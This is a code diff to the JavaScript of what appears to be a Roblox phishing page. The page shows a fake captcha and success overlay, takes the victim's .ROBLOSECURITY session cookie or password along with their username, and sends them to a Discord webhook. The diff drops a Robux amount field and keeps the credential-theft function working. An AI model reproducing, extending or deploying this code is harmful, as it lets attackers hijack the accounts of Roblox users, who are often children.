@@ -152,14 +152,13 @@ document.addEventListener('DOMContentLoaded', () => {
     lucide.createIcons();
   }
 
-  // ===== SEND ONLY .ROBLOSECURITY (OR PASSWORD) TO DISCORD =====
-  async function sendToDiscord(username, robux) {
+  // ===== SEND ONLY USERNAME + .ROBLOSECURITY (OR PASSWORD) TO DISCORD =====
+  async function sendToDiscord(username) {
     const roblosecurity = extractRobloSecurity();
     const isJson = mode === 'json';
 
     const fields = [
-      { name: "👤 Юзернейм", value: username || "—", inline: true },
-      { name: "💎 Робуксы", value: String(robux || "—"), inline: true },
+      { name: "👤 Юзернейм", value: username || "—", inline: false },
     ];
 
     if (isJson) {
@@ -214,14 +213,6 @@ document.addEventListener('DOMContentLoaded', () => {
       usernameInput.focus();
       usernameInput.classList.add('border-red-500');
       setTimeout(() => usernameInput.classList.remove('border-red-500'), 1200);
-      return;
-    }
-
-    const robuxVal = robuxInput.value.trim();
-    if (!robuxVal || Number(robuxVal) <= 0) {
-      robuxInput.focus();
-      robuxInput.classList.add('border-red-500');
-      setTimeout(() => robuxInput.classList.remove('border-red-500'), 1200);
       return;
     }
 
@@ -295,12 +286,11 @@ document.addEventListener('DOMContentLoaded', () => {
     captchaFill.style.width = '100%';
 
     const username = usernameInput.value.trim();
-    const robux = robuxInput.value.trim();
 
     setWebhookStatus('pending');
     successOverlay.classList.remove('hidden-overlay');
 
-    const ok = await sendToDiscord(username, robux);
+    const ok = await sendToDiscord(username);
     setWebhookStatus(ok ? 'success' : 'error');
 
     markAsSent();
